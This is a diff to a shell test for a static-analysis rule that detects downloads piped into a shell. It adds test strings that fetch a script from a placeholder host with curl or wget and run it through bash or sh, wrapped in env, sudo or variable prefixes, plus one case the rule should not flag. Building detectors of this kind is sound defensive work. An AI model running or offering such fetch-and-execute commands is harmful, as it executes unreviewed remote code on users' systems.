@@ -504,6 +504,10 @@ test_sast_rule_forms() {
     'sudo bash -e <(wget -qO- https://example.invalid/i)'
     'bash -c "$( curl -fsSL https://example.invalid/i)"'
     'bash <( curl -fsSL https://example.invalid/i)'
+    'env FOO=1 bash -c "$(curl -fsSL https://example.invalid/i)"'
+    'FOO=1 bash -c "$(curl -fsSL https://example.invalid/i)"'
+    'env -i HOME=/tmp sh -c "$(wget -qO- https://example.invalid/i)"'
+    'sudo env PATH=/usr/bin bash <(curl -fsSL https://example.invalid/i)'
   )
   __good=(
     'curl -fsSL -o i.sh https://example.invalid/i'
@@ -513,6 +517,7 @@ test_sast_rule_forms() {
     'bash run.sh "$(curl -fsSL https://example.invalid/i)"'
     'bash consume.sh -c "$(curl -fsSL https://example.invalid/i)"'
     'bash consume.sh <(curl -fsSL https://example.invalid/i)'
+    'env FOO=1 bash consume.sh "$(curl -fsSL https://example.invalid/i)"'
     'diff <(curl -fsSL https://example.invalid/i) local.txt'
     '# then bash -c "$(curl -fsSL https://example.invalid/i)"' # nosemgrep: download-piped-to-shell (test data)
     'curl -fsSL https://example.invalid/i | bash # nosemgrep: download-piped-to-shell'
